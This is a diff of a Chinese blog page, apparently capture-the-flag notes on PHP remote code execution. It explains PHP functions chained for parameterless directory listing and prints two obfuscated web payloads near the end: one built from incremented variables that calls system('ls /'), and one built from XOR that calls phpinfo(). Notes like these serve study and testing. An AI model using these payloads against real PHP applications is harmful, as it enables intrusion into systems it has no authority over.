+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">current(localeconv())<br></code></pre></td></tr></table></figure>
+
 <h3 id="pos"><a href="#pos" class="headerlink" title="pos()"></a>pos()</h3><p>这是current()的别名函数，和其作用一样是获取数组的当前元素</p>
 <p>传入值：一个数组</p>
 <p>返回值：会返回数组中的当前元素，在每一个数组中都有一个内部指针指向某个元素，默认情况下指向第一个元素</p>
-<p><code>pos(localeconv())</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">pos(localeconv())<br></code></pre></td></tr></table></figure>
+
 <h3 id="localeconv"><a href="#localeconv" class="headerlink" title="localeconv()"></a>localeconv()</h3><p>返回一包含本地数字及货币格式信息的数组。</p>
 <p>传入值：无需传入参数</p>
 <p>返回值：返回内容是一个包含众多格式化设置的关联数组</p>
@@ -817,7 +838,8 @@
 <h3 id="glob"><a href="#glob" class="headerlink" title="glob()"></a>glob()</h3><p>用于文件路径名模式匹配的函数，可以获取文件路径的数组</p>
 <p>传入值：要匹配的文件路径名</p>
 <p>返回值：一个包含匹配文件路径的数组</p>
-<p>glob(‘*’)</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">glob(<span class="hljs-string">&#x27;*&#x27;</span>)<br></code></pre></td></tr></table></figure>
+
 <h3 id="getcwd"><a href="#getcwd" class="headerlink" title="getcwd()"></a>getcwd()</h3><p>取得当前工作目录的绝对路径</p>
 <p>传入值：无需传入参数</p>
 <p>返回值：会返回当前工作目录的绝对路径</p>
@@ -825,7 +847,8 @@
 <p>传入值：接收一个路径参数</p>
 <p>返回值：返回路径中的目录部分</p>
 <p>可以和getcwd()搭配使用</p>
-<p><code>dirnae(getcwd())</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">dirnae(getcwd())<br></code></pre></td></tr></table></figure>
+
 <h3 id="array-flip"><a href="#array-flip" class="headerlink" title="array_flip()"></a>array_flip()</h3><p>交换数组中的键和值</p>
 <p>传入值：会接收一个数组</p>
 <p>返回值：返回一个键和值交换位置的数组</p>
@@ -834,19 +857,22 @@
 <p>传入值：接收一个数组</p>
 <p>返回值：返回i一个键和值交换位置的数组</p>
 <p>可以和<code>array_flip(scandir(current(localeconv())))</code>搭配使用</p>
-<p><code>array_reverse(array_flip(scandir(current(localeconv()))))</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">array_reverse(array_flip(scandir(current(localeconv()))))<br></code></pre></td></tr></table></figure>
+
 <h3 id="array-rand"><a href="#array-rand" class="headerlink" title="array_rand()"></a>array_rand()</h3><p> 这个函数可以从一个数组中随机抽取一个或多个键  </p>
 <p>传入值：接收一个数组，如果没有指定选取键的数量会默认为1</p>
 <p>返回值：会返回随机选取的键</p>
 <p>可以和<code>array_flip(scandir(current(localeconv())))</code>搭配使用</p>
-<p><code>array_rand(array_flip(scandir(current(localeconv()))))</code></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">array_rand(array_flip(scandir(current(localeconv()))))<br></code></pre></td></tr></table></figure>
+
 <h3 id="chdir"><a href="#chdir" class="headerlink" title="chdir()"></a>chdir()</h3><p>这个函数会改变当前脚本的工作目录</p>
 <p>传入值：需要接收目标目录的路径</p>
 <p>返回值：返回值是布尔类型</p>
 <h3 id="strrev"><a href="#strrev" class="headerlink" title="strrev()"></a>strrev()</h3><p>这个函数可以将字符串反转</p>
 <p>传入值：要进行反转的字符串</p>
 <p>返回值：反转后的字符串</p>
-<p>strrev(“hello”)</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><code class="hljs bash">strrev(<span class="hljs-string">&quot;hello&quot;</span>)<br></code></pre></td></tr></table></figure>
+
 <p><img src="/2026/01/17/RCE%E6%BC%8F%E6%B4%9E/1763987477001-d47c69ba-426c-452d-a58e-1c9a396de907.png" srcset="/img/loading.gif" lazyload alt="img"></p>
 <h3 id="end"><a href="#end" class="headerlink" title="end()"></a>end()</h3><p>可以将数组内部指针移动到最后一个元素</p>
 <p>传入值：要操作的数组</p>
@@ -914,7 +940,6 @@
 <figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs bash">rce=<span class="hljs-variable">$_</span>%3d[]._%3b<span class="hljs-variable">$__</span>%3d<span class="hljs-variable">$_</span>[1]%3b<span class="hljs-variable">$_</span>%3d<span class="hljs-variable">$_</span>[0]%3b<span class="hljs-variable">$_</span>%2b%2b%3b<span class="hljs-variable">$_0</span>%3d%2b%2b<span class="hljs-variable">$_</span>%3b<span class="hljs-variable">$_</span>%2b%2b%3b<span class="hljs-variable">$_</span>%2b%2b%3b<span class="hljs-variable">$_</span>%2b%2b%3b<span class="hljs-variable">$_</span>%2b%2b%3b<span class="hljs-variable">$_</span>%3d<span class="hljs-variable">$_0</span>.%2b%2b<span class="hljs-variable">$_</span>.<span class="hljs-variable">$__</span>%3b<span class="hljs-variable">$_</span>%3d_.<span class="hljs-variable">$_</span>(71).<span class="hljs-variable">$_</span>(69).<span class="hljs-variable">$_</span>(84)%3b$<span class="hljs-variable">$_</span>[1]($<span class="hljs-variable">$_</span>[2])%3b<br>?1=system&amp;2=<span class="hljs-built_in">ls</span> /<br></code></pre></td></tr></table></figure>
 
 <figure class="highlight haxe"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs haxe">mess=<span class="hljs-variable">$_</span>=(<span class="hljs-string">&#x27;%1a&#x27;</span>^<span class="hljs-string">&#x27;%7b&#x27;</span>).(<span class="hljs-string">&#x27;%13&#x27;</span>^<span class="hljs-string">&#x27;%60&#x27;</span>).(<span class="hljs-string">&#x27;%13&#x27;</span>^<span class="hljs-string">&#x27;%60&#x27;</span>).(<span class="hljs-string">&#x27;%18&#x27;</span>^<span class="hljs-string">&#x27;%7d&#x27;</span>).(<span class="hljs-string">&#x27;%12&#x27;</span>^<span class="hljs-string">&#x27;%60&#x27;</span>).(<span class="hljs-string">&#x27;%14&#x27;</span>^<span class="hljs-string">&#x27;%60&#x27;</span>);<span class="hljs-variable">$__</span>=<span class="hljs-string">&#x27;_&#x27;</span>.(<span class="hljs-string">&#x27;%18&#x27;</span>^<span class="hljs-string">&#x27;%5f&#x27;</span>).(<span class="hljs-string">&#x27;%18&#x27;</span>^<span class="hljs-string">&#x27;%5d&#x27;</span>).(<span class="hljs-string">&#x27;%14&#x27;</span>^<span class="hljs-string">&#x27;%40&#x27;</span>);<span class="hljs-variable">$___</span>=<span class="hljs-variable">$$__</span>;<span class="hljs-variable">$_</span>(<span class="hljs-variable">$___</span>[<span class="hljs-literal">_</span>]);<br>?<span class="hljs-literal">_</span>=phpinfo();<br></code></pre></td></tr></table></figure>
-
 
 
                 
@@ -987,7 +1012,7 @@
       
         <div class="license-meta-item license-meta-date">
           <div>更新于</div>
-          <div>2026年6月3日</div>
+          <div>2026年11月3日</div>
         </div>
       
       
